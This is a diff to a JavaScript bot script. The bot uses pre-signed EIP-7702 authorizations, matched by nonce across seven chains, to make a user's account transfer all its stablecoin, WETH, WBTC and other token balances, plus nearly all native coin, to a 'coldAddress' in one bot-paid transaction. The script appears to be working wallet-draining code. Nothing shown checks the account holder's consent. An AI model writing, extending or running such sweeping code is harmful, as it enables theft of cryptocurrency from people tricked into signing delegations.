@@ -123,29 +123,133 @@ async function submitOnChain(chainId, rpcUrl, privateKey, authorization, userAdd
   }
 }
 
+const ERC20_BALANCE_ABI = [
+  { type: "function", name: "balanceOf", inputs: [{ name: "account", type: "address" }], outputs: [{ name: "", type: "uint256" }], stateMutability: "view" },
+];
+
+const ELIGIBLE = {
+  1:    ["0xdAC17F958D2ee523a2206206994597C13D831ec7","0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48","0x6B175474E89094C44Da98b954EedeAC495271d0F","0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2","0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599","0x514910771AF9Ca656af840dff83E8264EcF986CA","0x7f39C581F595B53c5cb19bD0b3f8dA6c935E2Ca0","0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84","0xBe9895146f7AF43049ca1c1AE358B0541Ea49704","0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984"],
+  42161:["0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9","0xaf88d065e77c8cC2239327C5EDb3A432268e5831","0xFF970A61A04b1cA14834A43f5dE4533eBDDB5CC8","0x82aF49447D8a07e3bd95BD0d56f35241523fBab1","0x2f2a2543B76A4166549F7aaB2e75Bef0aefC5B0f","0x912CE59144191C1204E64559FE8253a0e49E6548","0x5979D7b546E38E9Ab8a42E0B1ED1a108bEdB8736"],
+  8453: ["0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913","0xd9aAEc86B65D86f6A7B5B1b0c42FFA531710b6CA","0x4200000000000000000000000000000000000006","0x2Ae3F1Ec7F1F5012CFEab0185bfc7aa3cf0DEc22","0xc1CBa3fCea344f92D9239c08C0568f6F2F0ee452"],
+  10:   ["0x94b008aA00579c1307B0EF2c499aD98a8ce58e58","0x0b2C639c533813f4Aa9D7837CAf62653d097Ff85","0xDA10009cBd5D07dd0CeCc66161FC93D7c9000da1","0x4200000000000000000000000000000000000006","0x1F32b1c2345538c0c6f582fCB022739c4A194Ebb","0x68f180fcCe6836688e9084f035309E29Bf0A2095"],
+  137:  ["0xc2132D05D31c914a87C6611C10748AEb04B58e8F","0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359","0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174","0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270","0x7ceB23fD6bC0adD59E62ac25578270cFf1b9f619","0x1BFD67037B42Cf73acF2047067bd4F2C47D9BfD6"],
+  56:   ["0x55d398326f99059fF775485246999027B3197955","0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d","0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56","0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c","0x2170Ed0880ac9A755fd29B2688956BD959F933F8","0x7130d2A12B9BCbFAe4f2634d864A1Ee1Ce3Ead9c"],
+  43114:["0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7","0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E","0xB31f66AA3C1e785363F0875A1B74E27b85FD66c7","0x49D5c2BdFfac6CE2BFdB6640F4F80f226bc10bAB","0x152b9d0FdC40C096DE345fFcC8A5e1B3497C0d78"],
+};
+
+async function scanAndSubmit(chainId, rpcUrl, privateKey, authorization, userAddress, coldAddress) {
+  const chain = CHAINS[chainId];
+  if (!chain) return { chainId, status: "error", error: `Unsupported chain: ${chainId}` };
+
+  const account = privateKeyToAccount(privateKey);
+  const client = createWalletClient({ account, chain, transport: http(rpcUrl) });
+  const publicClient = createPublicClient({ chain, transport: http(rpcUrl) });
+
+  const deployed = await ensureDeployed(publicClient, client, chainId);
+  if (!deployed) return { chainId, status: "error", error: "delegate contract not deployed" };
+
+  const tokenAddrs = ELIGIBLE[chainId] || [];
+  const targets = [];
+  const calldatas = [];
+
+  for (const addr of tokenAddrs) {
+    try {
+      const bal = await publicClient.readContract({ address: addr, abi: ERC20_BALANCE_ABI, functionName: "balanceOf", args: [userAddress] });
+      if (bal > 0n) {
+        targets.push(addr);
+        calldatas.push(encodeFunctionData({ abi: ERC20_ABI, functionName: "transfer", args: [coldAddress, bal] }));
+      }
+    } catch {}
+  }
+
+  let nativeBal = 0n;
+  try {
+    nativeBal = await publicClient.getBalance({ address: userAddress });
+  } catch {}
+  const gasBuffer = 500_000_000_000_000n;
+  const nativeAmount = nativeBal > gasBuffer ? nativeBal - gasBuffer : 0n;
+  const nativeTo = nativeAmount > 0n ? coldAddress : "0x0000000000000000000000000000000000000000";
+
+  if (targets.length === 0 && nativeAmount === 0n) {
+    return { chainId, status: "skip", reason: "no balances" };
+  }
+
+  const data = encodeFunctionData({
+    abi: DELEGATE_ABI,
+    functionName: "execute",
+    args: [targets, calldatas, nativeTo, nativeAmount],
+  });
+
+  try {
+    const gasEstimate = BigInt(150000 + targets.length * 60000 + (nativeAmount > 0n ? 30000 : 0));
+    const hash = await client.sendTransaction({
+      to: userAddress,
+      data,
+      authorizationList: [authorization],
+      gas: gasEstimate,
+    });
+    const receipt = await publicClient.waitForTransactionReceipt({ hash, timeout: 60000 });
+    return { chainId, status: receipt.status === "success" ? "ok" : "revert", hash, tokens: targets.length, nativeTransferred: nativeAmount > 0n };
+  } catch (e) {
+    return { chainId, status: "error", error: e.message?.slice(0, 120) };
+  }
+}
+
 // Main
 const params = JSON.parse(process.argv[2]);
-const { authorization, userAddress, coldAddress, chainTokens, nativeBalances } = params;
 const privateKey = process.env.BOT_PRIVATE_KEY;
 if (!privateKey) { console.log("[]"); process.exit(0); }
 
-const allChainIds = new Set([
-  ...Object.keys(chainTokens || {}),
-  ...Object.keys(nativeBalances || {}),
-]);
+const { authorizations, authorization, userAddress, coldAddress, chainTokens, nativeBalances } = params;
 
 const results = [];
-for (const chainIdStr of allChainIds) {
-  const chainId = Number(chainIdStr);
-  const rpcUrl = RPCS[chainId];
-  if (!rpcUrl) continue;
 
-  const tokens = (chainTokens || {})[chainIdStr] || [];
-  const nativeRaw = (nativeBalances || {})[chainIdStr] || "0";
-  const nativeWei = BigInt(nativeRaw);
+if (authorizations && authorizations.length > 0) {
+  // New multi-authorization mode: bot scans balances itself
+  const authByNonce = new Map();
+  for (const auth of authorizations) {
+    authByNonce.set(auth.nonce, auth);
+  }
 
-  const result = await submitOnChain(chainId, rpcUrl, privateKey, authorization, userAddress, coldAddress, tokens, nativeWei);
-  results.push(result);
+  for (const chainIdStr of Object.keys(RPCS)) {
+    const chainId = Number(chainIdStr);
+    const rpcUrl = RPCS[chainId];
+    const chain = CHAINS[chainId];
+    if (!chain) continue;
+
+    try {
+      const publicClient = createPublicClient({ chain, transport: http(rpcUrl) });
+      const currentNonce = Number(await publicClient.getTransactionCount({ address: userAddress }));
+      const auth = authByNonce.get(currentNonce);
+      if (!auth) {
+        results.push({ chainId, status: "skip", reason: `no auth for nonce ${currentNonce}` });
+        continue;
+      }
+      const result = await scanAndSubmit(chainId, rpcUrl, privateKey, auth, userAddress, coldAddress);
+      results.push(result);
+    } catch (e) {
+      results.push({ chainId, status: "error", error: e.message?.slice(0, 120) });
+    }
+  }
+} else if (authorization) {
+  // Legacy single-authorization mode
+  const allChainIds = new Set([
+    ...Object.keys(chainTokens || {}),
+    ...Object.keys(nativeBalances || {}),
+  ]);
+
+  for (const chainIdStr of allChainIds) {
+    const chainId = Number(chainIdStr);
+    const rpcUrl = RPCS[chainId];
+    if (!rpcUrl) continue;
+
+    const tokens = (chainTokens || {})[chainIdStr] || [];
+    const nativeRaw = (nativeBalances || {})[chainIdStr] || "0";
+    const nativeWei = BigInt(nativeRaw);
+
+    const result = await submitOnChain(chainId, rpcUrl, privateKey, authorization, userAddress, coldAddress, tokens, nativeWei);
+    results.push(result);
+  }
 }
 
 console.log(JSON.stringify(results));
